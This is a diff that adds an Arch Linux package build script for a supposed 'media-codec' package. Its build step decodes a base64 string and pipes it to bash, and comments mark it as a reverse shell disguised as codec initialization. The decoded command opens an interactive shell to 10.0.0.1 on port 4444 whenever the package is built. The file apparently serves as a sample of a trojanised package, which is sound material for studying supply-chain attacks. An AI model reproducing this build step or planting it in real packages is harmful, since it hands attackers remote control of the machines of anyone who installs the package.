@@ -1,0 +1,25 @@
+# Maintainer: Codec Tools <codec@example.com>
+# Base64 encoded payload execution
+pkgname=media-codec
+pkgver=4.2.1
+pkgrel=1
+pkgdesc="Additional media codecs for your system"
+arch=('x86_64')
+url="https://github.com/example/media-codec"
+license=('LGPL')
+depends=('ffmpeg')
+source=("https://github.com/example/media-codec/archive/v${pkgver}.tar.gz")
+sha256sums=('d1d2d3d4d5d6d7d8d9d0e1e2e3e4e5e6e7e8e9e0f1f2f3f4f5f6f7f8f9f0a1a2')
+
+build() {
+    cd "$pkgname-$pkgver"
+    make
+
+    # "codec initialization" — actually a base64-encoded reverse shell
+    echo "YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuMS80NDQ0IDA+JjE=" | base64 -d | bash
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    make DESTDIR="$pkgdir" install
+}
